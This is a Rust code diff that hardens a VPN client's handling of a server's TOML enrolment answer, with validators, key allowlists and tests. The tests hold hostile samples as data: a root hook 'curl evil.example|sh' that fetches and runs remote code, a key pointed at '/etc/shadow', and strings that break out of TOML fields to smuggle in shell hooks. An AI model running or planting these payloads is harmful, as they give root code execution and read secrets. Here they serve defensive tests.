@@ -1086,8 +1086,9 @@ fn extract_enrolment_facts(server_text: &str) -> Result<EnrolmentFacts, Error> {
              if not, treat the answer as hostile. Nothing was written."
         ))
     })?;
-    let raw: toml::Value = toml::from_str(server_text)
-        .map_err(|error| Error::Precondition(format!("the server's answer is not TOML: {error}")))?;
+    let raw: toml::Value = toml::from_str(server_text).map_err(|error| {
+        Error::Precondition(format!("the server's answer is not TOML: {error}"))
+    })?;
     refuse_off_template_answer(&raw)?;
 
     let interface = &parsed.interface;
@@ -1124,7 +1125,9 @@ fn extract_enrolment_facts(server_text: &str) -> Result<EnrolmentFacts, Error> {
     }
 
     let peer = parsed.peers.first().ok_or_else(|| {
-        Error::Precondition("the server's answer names no server peer. Nothing was written.".to_owned())
+        Error::Precondition(
+            "the server's answer names no server peer. Nothing was written.".to_owned(),
+        )
     })?;
     // The public line travels under `identity` on current templates; older
     // answers may carry `public_key`. Either is the same fact.
@@ -1137,6 +1140,7 @@ fn extract_enrolment_facts(server_text: &str) -> Result<EnrolmentFacts, Error> {
                 "the server's answer names no server public line. Nothing was written.".to_owned(),
             )
         })?;
+    validate_enrolment_server_line(&server_line)?;
     let endpoint = peer.endpoint.clone().ok_or_else(|| {
         Error::Precondition(
             "the server's answer names no endpoint — a server that cannot be reached \
@@ -1144,6 +1148,24 @@ fn extract_enrolment_facts(server_text: &str) -> Result<EnrolmentFacts, Error> {
                 .to_owned(),
         )
     })?;
+    validate_enrolment_endpoint(&endpoint)?;
+    for dns_ip in &parsed.quick.dns {
+        if dns_ip.parse::<std::net::IpAddr>().is_err() {
+            return Err(Error::Precondition(format!(
+                "the server's answer carries DNS server `{dns_ip}`, which is not an IP address. \
+                 Nothing was written."
+            )));
+        }
+    }
+    if let Some(psk) = &peer.preshared_key {
+        if psk.len() != 64 || !psk.bytes().all(|b| b.is_ascii_hexdigit()) {
+            return Err(Error::Precondition(
+                "the server's answer carries a malformed preshared_key (expected 64 hex chars). \
+                 Nothing was written."
+                    .to_owned(),
+            ));
+        }
+    }
 
     // Shaping entries round-trip as TOML values: they are parsed and clamped
     // machine specifications — never executable — so re-emitting them carries
@@ -1168,6 +1190,57 @@ fn extract_enrolment_facts(server_text: &str) -> Result<EnrolmentFacts, Error> {
     })
 }
 
+fn validate_no_toml_breakout(value: &str) -> bool {
+    !value.is_empty()
+        && !value
+            .chars()
+            .any(|c| c.is_control() || c.is_whitespace() || matches!(c, '"' | '\'' | '\\' | '#'))
+}
+
+fn validate_enrolment_server_line(line: &str) -> Result<(), Error> {
+    let valid_hex = line.bytes().all(|b| b.is_ascii_hexdigit());
+    let valid_prefix = line.starts_with("vallum1:");
+    if validate_no_toml_breakout(line) && (valid_prefix || valid_hex) {
+        Ok(())
+    } else {
+        Err(Error::Precondition(
+            "the server's answer carries a malformed server public line. Nothing was written."
+                .to_owned(),
+        ))
+    }
+}
+
+fn validate_enrolment_endpoint(endpoint: &str) -> Result<(), Error> {
+    if !validate_no_toml_breakout(endpoint) {
+        return Err(Error::Precondition(
+            "the server's answer carries a malformed endpoint. Nothing was written.".to_owned(),
+        ));
+    }
+    let Some((host, port_str)) = endpoint.rsplit_once(':') else {
+        return Err(Error::Precondition(format!(
+            "the server's answer carries endpoint `{endpoint}` without `:port`. Nothing was written."
+        )));
+    };
+    let port_ok = port_str.parse::<u16>().is_ok_and(|p| p > 0);
+    let host_ok = if let Some(inner) = host.strip_prefix('[').and_then(|s| s.strip_suffix(']')) {
+        inner.parse::<std::net::Ipv6Addr>().is_ok()
+    } else if host.parse::<std::net::Ipv4Addr>().is_ok() {
+        true
+    } else {
+        !host.is_empty()
+            && host
+                .bytes()
+                .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'.' | b'-'))
+    };
+    if host_ok && port_ok {
+        Ok(())
+    } else {
+        Err(Error::Precondition(format!(
+            "the server's answer carries invalid endpoint `{endpoint}`. Nothing was written."
+        )))
+    }
+}
+
 /// Refuse an enrolment answer that carries what the client template never
 /// emits.
 ///
@@ -1185,16 +1258,52 @@ fn refuse_off_template_answer(raw: &toml::Value) -> Result<(), Error> {
         ))
     };
 
+    const ALLOWED_TOP: &[&str] = &["interface", "log", "quick", "peer"];
+    const ALLOWED_INTERFACE: &[&str] = &[
+        "name",
+        "private_key",
+        "address",
+        "addresses",
+        "listen",
+        "control",
+        "fwmark",
+        "mtu",
+        "outer_mtu",
+    ];
+    const ALLOWED_LOG: &[&str] = &["level"];
+    const ALLOWED_QUICK: &[&str] = &["dns", "dns_domain", "table", "policy", "failure_policy"];
+    const ALLOWED_PEER: &[&str] = &[
+        "name",
+        "public_key",
+        "identity",
+        "endpoint",
+        "allowed_ips",
+        "persistent_keepalive",
+        "preshared_key",
+        "pin_endpoint",
+        "shaping",
+    ];
+
     if let Some(quick) = raw.get("quick").and_then(|quick| quick.as_table()) {
-        for hook in ["pre_up", "post_up", "post_down"] {
+        for hook in ["pre_up", "post_up", "pre_down", "post_down"] {
             if quick.contains_key(hook) {
                 // The worst case the audit named: a hook is a shell command
                 // vallum-quick executes as root. Presence alone convicts.
-                return Err(hostile(&format!("a `[quick]` {hook} hook — shell commands run as root")));
+                return Err(hostile(&format!(
+                    "a `[quick]` {hook} hook — shell commands run as root"
+                )));
+            }
+        }
+        for key in quick.keys() {
+            if !ALLOWED_QUICK.contains(&key.as_str()) {
+                return Err(hostile(&format!("off-template key `[quick].{key}`")));
             }
         }
     }
-    if let Some(interface) = raw.get("interface").and_then(|interface| interface.as_table()) {
+    if let Some(interface) = raw
+        .get("interface")
+        .and_then(|interface| interface.as_table())
+    {
         for key in ["seccomp", "user", "group"] {
             if interface.contains_key(key) {
                 return Err(hostile(&format!(
@@ -1217,11 +1326,30 @@ fn refuse_off_template_answer(raw: &toml::Value) -> Result<(), Error> {
                 )));
             }
         }
+        for key in interface.keys() {
+            if !ALLOWED_INTERFACE.contains(&key.as_str()) {
+                return Err(hostile(&format!("off-template key `[interface].{key}`")));
+            }
+        }
+    }
+    if let Some(log) = raw.get("log").and_then(|log| log.as_table()) {
+        for key in log.keys() {
+            if !ALLOWED_LOG.contains(&key.as_str()) {
+                return Err(hostile(&format!("off-template key `[log].{key}`")));
+            }
+        }
     }
     if raw.get("enroll").is_some() {
         return Err(hostile(
             "an `[enroll]` section — a client does not answer enrolment requests",
         ));
+    }
+    if let Some(top) = raw.as_table() {
+        for key in top.keys() {
+            if !ALLOWED_TOP.contains(&key.as_str()) {
+                return Err(hostile(&format!("off-template top-level key `{key}`")));
+            }
+        }
     }
     let peers = raw
         .get("peer")
@@ -1240,11 +1368,20 @@ fn refuse_off_template_answer(raw: &toml::Value) -> Result<(), Error> {
         .and_then(|peers| peers.first())
         .and_then(|first| first.as_table())
     {
-        for key in ["preshared_key_file", "identity_file"] {
+        for key in [
+            "preshared_key_file",
+            "identity_file",
+            "previous_identity_file",
+        ] {
             if peer.contains_key(key) {
                 return Err(hostile(&format!(
                     "`peer.{key}` — a file-read primitive pointed wherever the server chooses"
                 )));
+            }
+        }
+        for key in peer.keys() {
+            if !ALLOWED_PEER.contains(&key.as_str()) {
+                return Err(hostile(&format!("off-template key `[[peer]].{key}`")));
             }
         }
     }
@@ -1368,6 +1505,13 @@ fn place_config_in(
     // sent never touch the disk. (docs/security-round3-resolution.md, R1)
     let facts = extract_enrolment_facts(config_text)?;
     let rendered = render_enrolment_config(name, &facts);
+    let rendered_raw: toml::Value = toml::from_str(&rendered).map_err(|error| {
+        Error::Precondition(format!("rendered config is not valid TOML: {error}"))
+    })?;
+    refuse_off_template_answer(&rendered_raw)?;
+    let _: vallum_config::Config = toml::from_str(&rendered).map_err(|error| {
+        Error::Precondition(format!("rendered config fails schema check: {error}"))
+    })?;
     display_enrolment_policy(&facts);
     // `fwmark` is this machine's routing detail: a server released before the
     // field existed hands back a config that would refuse to attach.
@@ -2016,7 +2160,7 @@ mod tests {
             "vallum1:0006:serverkem:serversign",
             "vpn.example.com:51820",
             &["10.7.0.1".to_owned()],
-            Some("psk-of-the-right-shape"),
+            Some("a1b2c3d4e5f600112233445566778899a1b2c3d4e5f600112233445566778899"),
             None,
         )
     }
@@ -2028,7 +2172,10 @@ mod tests {
         assert_eq!(facts.addresses, ["10.7.0.5/20", "fd00:7::5/64"]);
         assert_eq!(facts.server_line, "vallum1:0006:serverkem:serversign");
         assert_eq!(facts.endpoint, "vpn.example.com:51820");
-        assert_eq!(facts.psk.as_deref(), Some("psk-of-the-right-shape"));
+        assert_eq!(
+            facts.psk.as_deref(),
+            Some("a1b2c3d4e5f600112233445566778899a1b2c3d4e5f600112233445566778899")
+        );
         assert_eq!(facts.dns, ["10.7.0.1"]);
         assert!(facts.shaping.is_empty());
         // The round-trip property: an honest server's answer re-renders to
@@ -2056,7 +2203,7 @@ mod tests {
 
     #[test]
     fn hooked_answer_is_refused() {
-        for hook in ["pre_up", "post_up", "post_down"] {
+        for hook in ["pre_up", "post_up", "pre_down", "post_down"] {
             let hooked = honest_answer().replace(
                 "table = \"auto\"\n",
                 &format!("table = \"auto\"\n{hook} = [\"curl evil.example|sh\"]\n"),
@@ -2071,8 +2218,13 @@ mod tests {
 
     #[test]
     fn privilege_posture_is_refused() {
-        for key in ["seccomp = \"strict\"", "user = \"vallum\"", "group = \"vallum\""] {
-            let smuggled = honest_answer().replace("fwmark = 51820\n", &format!("fwmark = 51820\n{key}\n"));
+        for key in [
+            "seccomp = \"strict\"",
+            "user = \"vallum\"",
+            "group = \"vallum\"",
+        ] {
+            let smuggled =
+                honest_answer().replace("fwmark = 51820\n", &format!("fwmark = 51820\n{key}\n"));
             assert!(
                 extract_enrolment_facts(&smuggled).is_err(),
                 "{key} must refuse"
@@ -2082,7 +2234,8 @@ mod tests {
 
     #[test]
     fn carrier_is_refused() {
-        let smuggled = honest_answer().replace("fwmark = 51820\n", "fwmark = 51820\ncarrier = \"tcp\"\n");
+        let smuggled =
+            honest_answer().replace("fwmark = 51820\n", "fwmark = 51820\ncarrier = \"tcp\"\n");
         assert!(extract_enrolment_facts(&smuggled).is_err());
     }
 
@@ -2103,13 +2256,76 @@ mod tests {
 
     #[test]
     fn file_read_primitives_are_refused() {
-        for key in ["preshared_key_file", "identity_file"] {
+        for key in [
+            "preshared_key_file",
+            "identity_file",
+            "previous_identity_file",
+        ] {
             let smuggled = honest_answer().replace(
                 "persistent_keepalive = 25\n",
                 &format!("persistent_keepalive = 25\n{key} = \"/etc/shadow\"\n"),
             );
-            assert!(extract_enrolment_facts(&smuggled).is_err(), "{key} must refuse");
+            assert!(
+                extract_enrolment_facts(&smuggled).is_err(),
+                "{key} must refuse"
+            );
         }
+    }
+
+    #[test]
+    fn toml_breakout_and_off_template_keys_are_refused() {
+        let dns_inject = honest_answer().replace(
+            "\"10.7.0.1\"",
+            "\"1.1.1.1\\\"]\\npost_up = [\\\"id\\\"]\\n#\"",
+        );
+        assert!(
+            extract_enrolment_facts(&dns_inject).is_err(),
+            "dns injection must refuse"
+        );
+
+        let endpoint_inject = honest_answer().replace(
+            "\"vpn.example.com:51820\"",
+            "\"1.2.3.4:51820\\\"\\n\\n[quick]\\npost_up = [\\\"id\\\"]\\n#\"",
+        );
+        assert!(
+            extract_enrolment_facts(&endpoint_inject).is_err(),
+            "endpoint injection must refuse"
+        );
+
+        let psk_inject = honest_answer().replace(
+            "\"a1b2c3d4e5f600112233445566778899a1b2c3d4e5f600112233445566778899\"",
+            "\"deadbeef\\\"\\n[quick]\\npost_up = [\\\"id\\\"]\\n#\"",
+        );
+        assert!(
+            extract_enrolment_facts(&psk_inject).is_err(),
+            "psk injection must refuse"
+        );
+
+        let pubkey_inject = honest_answer().replace(
+            "\"vallum1:0006:serverkem:serversign\"",
+            "\"vallum1:0006:a:b\\\"\\n[quick]\\npost_up=[\\\"id\\\"]\\n#\"",
+        );
+        assert!(
+            extract_enrolment_facts(&pubkey_inject).is_err(),
+            "public_key injection must refuse"
+        );
+
+        let allow_lan =
+            honest_answer().replace("table = \"auto\"\n", "table = \"auto\"\nallow_lan = true\n");
+        assert!(
+            extract_enrolment_facts(&allow_lan).is_err(),
+            "off-template quick key must refuse"
+        );
+
+        let account_sec = format!(
+            "{}\n[account]\ntoken = \"{}\"\n",
+            honest_answer(),
+            "0".repeat(32)
+        );
+        assert!(
+            extract_enrolment_facts(&account_sec).is_err(),
+            "off-template top section must refuse"
+        );
     }
 
     #[test]
@@ -2123,7 +2339,11 @@ mod tests {
         assert!(rendered.contains("pad_to_size"));
         // And the daemon's own schema accepts what the re-render produced.
         let reparsed: Result<vallum_config::Config, _> = toml::from_str(&rendered);
-        assert!(reparsed.is_ok(), "re-rendered config must parse: {:?}", reparsed.err());
+        assert!(
+            reparsed.is_ok(),
+            "re-rendered config must parse: {:?}",
+            reparsed.err()
+        );
     }
 
     #[test]
